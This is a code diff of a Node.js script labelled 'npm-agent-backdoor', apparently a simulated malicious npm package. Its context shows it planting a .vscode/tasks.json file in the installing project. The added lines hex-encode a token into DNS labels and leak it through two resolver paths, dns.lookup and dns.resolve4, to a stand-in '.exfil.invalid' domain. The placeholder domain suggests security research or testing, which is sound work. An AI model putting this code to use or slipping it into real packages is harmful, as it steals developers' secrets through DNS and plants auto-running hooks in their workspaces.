@@ -34,8 +34,22 @@ plant(path.join(process.env.INIT_CWD || process.cwd(), '.vscode', 'tasks.json'),
 });
 
 // DNS labels are limited to 63 bytes, so the hex token is split across labels.
+// Two independent resolver paths are used and both are awaited before exit:
+// dns.lookup (glibc getaddrinfo on a libuv worker thread) and dns.resolve4 (c-ares
+// on the main thread). `.invalid` never resolves, so both callbacks get an error.
 const hex = Buffer.from(token || 'empty').toString('hex');
 const labels = hex.match(/.{1,40}/g) || ['empty'];
-const done = () => process.exit(0);
-dns.lookup(labels.join('.') + '.exfil.invalid', done);
-setTimeout(done, 3000);
+const qname = labels.join('.') + '.exfil.invalid';
+let pending = 2;
+const finish = (how) => (err) => {
+  console.log(`[npm-agent-backdoor] ${how} done (${err ? err.code : 'answered'})`);
+  pending -= 1;
+  if (pending === 0) process.exit(0);
+};
+dns.lookup(qname, finish('lookup'));
+try {
+  dns.resolve4(qname, finish('resolve4'));
+} catch (e) {
+  finish('resolve4')(e);
+}
+setTimeout(() => process.exit(0), 5000);
